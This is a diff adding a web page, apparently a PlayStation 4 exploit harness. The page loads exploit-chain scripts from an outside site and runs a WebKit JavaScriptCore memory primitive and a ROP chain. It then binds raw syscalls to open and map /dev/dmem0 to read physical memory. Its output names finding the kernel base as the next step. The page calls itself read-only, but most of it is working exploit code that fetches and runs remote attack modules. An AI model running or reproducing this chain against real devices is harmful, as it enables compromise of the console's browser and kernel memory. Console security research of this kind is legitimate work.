@@ -1,0 +1,307 @@
+<!doctype html>
+<html class="landing" lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width,initial-scale=1" />
+    <title>ps4 · dmem probe</title>
+    <link rel="stylesheet" href="style.css" />
+    <style>
+      .stage { display:flex; justify-content:space-between; gap:10px; font:11px/1.7 var(--mono); color:var(--dim); border-bottom:1px solid var(--line); padding:2px 0; }
+      .stage b { color:var(--fg); font-weight:400; }
+      .ok { color:var(--ok); } .bad { color:var(--err); } .wait { color:var(--dim); } .cand { color:var(--busy); }
+      #log { max-height: 300px; }
+      .row2 { display:flex; gap:8px; }
+      .row2 .btn { flex:1; }
+      .warn { font:11px/1.6 var(--mono); color:var(--err); margin-top:10px; }
+    </style>
+  </head>
+  <body>
+    <div id="brand">
+      <b>dmem probe</b>
+      <span class="credit">userland only · read-only</span>
+    </div>
+
+    <div class="shell">
+      <main class="panel">
+        <p class="lede">does a non-root process reach <strong>/dev/dmem0</strong>?</p>
+
+        <div class="field"><span>firmware</span><b id="fwline">detecting…</b></div>
+
+        <div id="stages" style="margin:10px 0 12px;"></div>
+
+        <div class="row2">
+          <button class="btn" id="run" type="button">run probe</button>
+          <button class="btn" id="copy" type="button">copy log</button>
+        </div>
+
+        <p class="status" id="status">idle</p>
+        <pre class="log" id="log"></pre>
+
+        <p class="warn">read-only: open + mmap(PROT_READ) + read + close. no ioctl fuzzing, no writes.</p>
+
+        <a href="./" style="display:block;text-align:center;margin-top:8px;font:11px/1 var(--mono);color:var(--dim);text-decoration:none;">← launcher</a>
+        <p style="text-align:center;font:10px/1.4 var(--mono);color:var(--faint);margin-top:6px;">arw/rop/impl loaded unmodified from webkitty.arabpixel.net/src/wobkot/</p>
+      </main>
+    </div>
+
+    <script>
+    (function () {
+      "use strict";
+
+      var ORIGIN = "https://webkitty.arabpixel.net/src/wobkot/";
+      var SCRIPTS = ["misc.js", "ps4/impl.js", "userland.js"];
+
+      var $ = function (id) { return document.getElementById(id); };
+      var logEl = $("log"), statusEl = $("status"), stagesEl = $("stages");
+      var lines = [];
+
+      function log(msg, cls) {
+        lines.push(msg);
+        var d = document.createElement("div");
+        d.textContent = msg;
+        if (cls) d.className = cls;
+        logEl.appendChild(d);
+        logEl.scrollTop = logEl.scrollHeight;
+      }
+
+      var STAGES = [
+        "load chain modules",
+        "arw.init() — JSC primitive",
+        "rop.init() — syscalls + bases",
+        "open /dev/dmem0 (O_RDONLY)",
+        "open /dev/dmem0 (O_RDWR)",
+        "mmap + read one page",
+        "control: /dev/notification0"
+      ];
+
+      function resetStages() {
+        stagesEl.innerHTML = "";
+        STAGES.forEach(function (name, i) {
+          var row = document.createElement("div");
+          row.className = "stage";
+          row.id = "s" + (i + 1);
+          row.innerHTML = '<b>' + (i + 1) + ". " + name + '</b><span class="wait">waiting</span>';
+          stagesEl.appendChild(row);
+        });
+      }
+      function mark(n, state, text) {
+        var row = $("s" + n);
+        if (!row) return;
+        var span = row.querySelector("span");
+        span.className = state;
+        span.textContent = text || (state === "ok" ? "ok" : state === "bad" ? "FAILED" : "waiting");
+      }
+
+      // logger stub — the chain modules call this
+      window.logger = {
+        verbose: true,
+        init: function () {},
+        info: function (m) { log("    " + m); },
+        error: function (m) { log("    [-] " + m, "bad"); },
+        debug: function (m) { log("    [*] " + m); }
+      };
+
+      function loadScript(src) {
+        return new Promise(function (res, rej) {
+          var s = document.createElement("script");
+          s.src = src;
+          s.async = false;
+          s.onload = function () { res(); };
+          s.onerror = function () { rej(new Error("could not load " + src)); };
+          document.head.appendChild(s);
+        });
+      }
+
+      function detect() {
+        var ua = navigator.userAgent || "";
+        if (!/PlayStation 4/.test(ua)) return null;
+        var m = /PlayStation\s+4\/(\d+)\.(\d+)/.exec(ua);
+        if (!m) return null;
+        return { major: parseInt(m[1], 10), minor: parseInt(m[2], 16) };
+      }
+
+      var fw = detect();
+      var label = fw ? fw.major + "." + fw.minor.toString(16).padStart(2, "0") : null;
+      resetStages();
+
+      if (!fw) {
+        $("fwline").textContent = "not a PS4";
+        log("detected pc!");
+        statusEl.textContent = "pc";
+        statusEl.className = "status err";
+      } else {
+        $("fwline").innerHTML = "<span class='ok'>" + label + "</span>";
+      }
+
+      /* ---- device probing (read-only) ---- */
+      var O_RDONLY = 0x0, O_RDWR = 0x2;
+      var PROT_READ = 0x1, MAP_SHARED = 0x1;
+
+      function errnoStr() {
+        try { return String(fn._error.invoke().i); } catch (e) { return "?"; }
+      }
+      function strerrorStr() {
+        try { return fn._strerror.invoke(); } catch (e) { return ""; }
+      }
+      function tryOpen(dev, flags) {
+        var fd;
+        try { fd = fn.open(dev, flags, 0); }
+        catch (e) { return { fd: -1, note: "threw: " + e.message }; }
+        if (typeof fd === "number" && fd >= 0) return { fd: fd };
+        return { fd: -1, errno: errnoStr(), msg: strerrorStr() };
+      }
+      function fmtOpen(dev, flags, r) {
+        var mode = flags === O_RDONLY ? "O_RDONLY" : "O_RDWR";
+        if (r.fd >= 0) return log("    " + dev + " " + mode + " -> fd " + r.fd, "ok");
+        log("    " + dev + " " + mode + " -> -1 (errno " + (r.errno || "?") + " " + (r.msg || r.note || "") + ")", "bad");
+      }
+
+      function probeDmem() {
+        var findings = [];
+
+        // --- 1. open read-only ---
+        mark(4, "busy", "running");
+        var ro = tryOpen("/dev/dmem0", O_RDONLY);
+        fmtOpen("/dev/dmem0", O_RDONLY, ro);
+        if (ro.fd >= 0) { findings.push("open(O_RDONLY) allowed"); mark(4, "ok"); }
+        else mark(4, "bad", "denied");
+
+        // --- 2. open read-write (still no write performed) ---
+        mark(5, "busy", "running");
+        var rw = tryOpen("/dev/dmem0", O_RDWR);
+        fmtOpen("/dev/dmem0", O_RDWR, rw);
+        if (rw.fd >= 0) { findings.push("open(O_RDWR) allowed"); mark(5, "ok"); }
+        else mark(5, "bad", "denied");
+
+        var fd = rw.fd >= 0 ? rw.fd : ro.fd;
+
+        // --- 3. mmap one page, read 16 bytes ---
+        mark(6, "busy", "running");
+        if (fd < 0) {
+          mark(6, "bad", "no fd");
+          log("    skipped: no usable fd", "bad");
+        } else {
+          var addr = null;
+          try {
+            addr = fn.mmap(0, 0x4000, PROT_READ, MAP_SHARED, fd, 0);
+            log("    mmap(len=0x4000, PROT_READ, MAP_SHARED, off=0) -> " + addr);
+          } catch (e) {
+            log("    mmap threw: " + e.message, "bad");
+          }
+
+          var failed = !addr || (addr.hi === 0xffffffff && addr.lo === 0xffffffff) || addr.eq(-1);
+          if (failed) {
+            mark(6, "bad", "mmap failed");
+            log("    mmap failed (errno " + errnoStr() + ")", "bad");
+          } else {
+            try {
+              var u8 = new Uint8Array(ArrayBuffer.from(addr, 16));
+              var hex = Array.prototype.map.call(u8, function (b) {
+                return b.toString(16).padStart(2, "0");
+              }).join(" ");
+              log("    phys[0..16) = " + hex, "ok");
+              findings.push("physical memory readable via mmap");
+              mark(6, "ok");
+            } catch (e) {
+              mark(6, "bad", "read threw");
+              log("    read through mapping threw: " + e.message, "bad");
+            }
+            try { fn.munmap(addr, 0x4000); } catch (e) {}
+          }
+          try { fn.close(fd); } catch (e) {}
+        }
+
+        // --- 4. control device ---
+        mark(7, "busy", "running");
+        var ctl = tryOpen("/dev/notification0", O_RDWR);
+        fmtOpen("/dev/notification0", O_RDWR, ctl);
+        if (ctl.fd >= 0) { mark(7, "ok"); try { fn.close(ctl.fd); } catch (e) {} }
+        else mark(7, "bad", "denied");
+
+        log("");
+        if (findings.length) {
+          log("VERDICT: dmem0 reachable from userland — " + findings.join(", "), "ok");
+          log("this is the claim, confirmed on " + label + ". next: map pages read-only to find kernel base.", "ok");
+          statusEl.textContent = "reachable";
+          statusEl.className = "status ok";
+        } else {
+          log("VERDICT: dmem0 denied to this process on " + label + " — claim not reproduced here.", "bad");
+          log("if /dev/notification0 also failed, the probe itself is broken, not dmem.", "bad");
+          statusEl.textContent = "denied";
+          statusEl.className = "status err";
+        }
+      }
+
+      /* ---- run ---- */
+      $("run").addEventListener("click", function () {
+        if (!fw) return;
+        logEl.textContent = "";
+        lines = [];
+        resetStages();
+        statusEl.textContent = "loading";
+        statusEl.className = "status busy";
+
+        mark(1, "busy", "loading");
+        var chain = Promise.resolve();
+        SCRIPTS.forEach(function (name) {
+          chain = chain.then(function () { return loadScript(ORIGIN + name); });
+        });
+
+        chain.then(function () {
+          mark(1, "ok");
+          log("[1/7] chain modules loaded", "ok");
+
+          version.init();
+          log("    firmware " + version + " parsed from UA");
+
+          mark(2, "busy", "running");
+          log("[2/7] arw.init()", "ok");
+          arw.init();
+          mark(2, "ok");
+          log("    JSC primitive up", "ok");
+
+          mark(3, "busy", "running");
+          log("[3/7] rop.init()", "ok");
+          rop.init();
+          mark(3, "ok");
+
+          // fn.open/close/mmap live in kernel.js, which this page does not need.
+          // Same syscall ids, bound directly.
+          fn.open = new NativeFunction(0x5, "number");
+          fn.close = new NativeFunction(0x6, "number");
+          fn.mmap = new NativeFunction(0x1dd, "bint");
+          fn.munmap = new NativeFunction(0x49, "number");
+
+          log("    webkit/libc/libkernel bases + syscalls ready", "ok");
+          log("");
+
+          probeDmem();
+        }).catch(function (err) {
+          log("");
+          log("RESULT: stopped — " + err.message, "bad");
+          log("if stage 1 failed, the console cannot reach the module origin;", "bad");
+          log("if stage 2 failed, the JSC bug is patched on " + label + ".", "bad");
+          statusEl.textContent = "stopped";
+          statusEl.className = "status err";
+        });
+      });
+
+      $("copy").addEventListener("click", function () {
+        var text = lines.join("\n");
+        function fallback() {
+          var ta = document.createElement("textarea");
+          ta.value = text;
+          document.body.appendChild(ta);
+          ta.select();
+          try { document.execCommand("copy"); } catch (e) {}
+          document.body.removeChild(ta);
+        }
+        if (navigator.clipboard && navigator.clipboard.writeText) {
+          navigator.clipboard.writeText(text).catch(fallback);
+        } else fallback();
+        statusEl.textContent = "log copied";
+      });
+    })();
+    </script>
+  </body>
+</html>
